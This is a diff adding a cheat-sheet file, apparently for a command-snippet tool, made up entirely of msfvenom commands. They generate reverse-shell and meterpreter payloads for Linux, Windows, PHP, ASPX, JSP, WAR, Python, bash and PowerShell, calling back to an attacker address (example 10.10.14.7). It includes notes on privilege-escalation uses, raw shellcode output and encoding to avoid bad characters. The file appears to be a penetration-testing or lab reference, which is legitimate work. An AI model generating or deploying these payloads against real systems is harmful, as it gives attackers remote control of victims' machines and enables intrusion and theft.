@@ -1,0 +1,71 @@
+% payloads, msfvenom
+@ vars-common
+
+; Generate payloads. Set LHOST/LPORT via env: export attacker_ip=10.10.14.7
+; Catch stageless shells with `nc -lvnp <port>`; staged (meterpreter) need
+; multi/handler (see tools/metasploit.cheat). List options:
+;   msfvenom --list payloads | grep <os>     msfvenom --list formats
+
+$ port: echo '443 4444 9001' | tr ' ' '\n'
+$ lhost: if [[ ! -z $attacker_ip ]]; then echo $attacker_ip; else ip -br -4 addr | awk '$1!="lo"{split($3,a,"/");print a[1]}'; fi
+
+; ---- Linux ----
+
+# linux x64 ELF, staged meterpreter
+msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=<lhost> LPORT=<port> -f elf -o shell.elf
+
+# linux x64 ELF, stageless shell (catch with nc)
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=<lhost> LPORT=<port> -f elf -o shell.elf
+
+; ---- Windows ----
+
+# windows x64 EXE, staged meterpreter
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<lhost> LPORT=<port> -f exe -o shell.exe
+
+# windows x64 EXE, stageless shell (catch with nc)
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=<lhost> LPORT=<port> -f exe -o shell.exe
+
+# windows DLL
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<lhost> LPORT=<port> -f dll -o x.dll
+
+# windows MSI (pairs with AlwaysInstallElevated)
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=<lhost> LPORT=<port> -f msi -o setup.msi
+
+# windows service EXE (for weak-service-perm privesc, runs then exits cleanly)
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=<lhost> LPORT=<port> -f exe-service -o svc.exe
+
+; ---- Web payloads ----
+
+# php
+msfvenom -p php/reverse_php LHOST=<lhost> LPORT=<port> -f raw -o shell.php
+
+# php meterpreter (prepend <?php after generation if needed)
+msfvenom -p php/meterpreter/reverse_tcp LHOST=<lhost> LPORT=<port> -f raw -o shell.php
+
+# asp / aspx
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=<lhost> LPORT=<port> -f aspx -o shell.aspx
+
+# jsp
+msfvenom -p java/jsp_shell_reverse_tcp LHOST=<lhost> LPORT=<port> -f raw -o shell.jsp
+
+# war (Tomcat deploy)
+msfvenom -p java/jsp_shell_reverse_tcp LHOST=<lhost> LPORT=<port> -f war -o shell.war
+
+; ---- Scripts ----
+
+# python
+msfvenom -p python/meterpreter/reverse_tcp LHOST=<lhost> LPORT=<port> -f raw -o shell.py
+
+# bash
+msfvenom -p cmd/unix/reverse_bash LHOST=<lhost> LPORT=<port> -f raw -o shell.sh
+
+# powershell command (paste/run directly)
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<lhost> LPORT=<port> -f psh-cmd
+
+; ---- Shellcode / tricks ----
+
+# raw C-style shellcode for an exploit
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=<lhost> LPORT=<port> -f c
+
+# avoid bad chars (e.g. null, newline) and encode
+msfvenom -p windows/shell_reverse_tcp LHOST=<lhost> LPORT=<port> -b '\x00\x0a\x0d' -e x86/shikata_ga_nai -f exe -o shell.exe
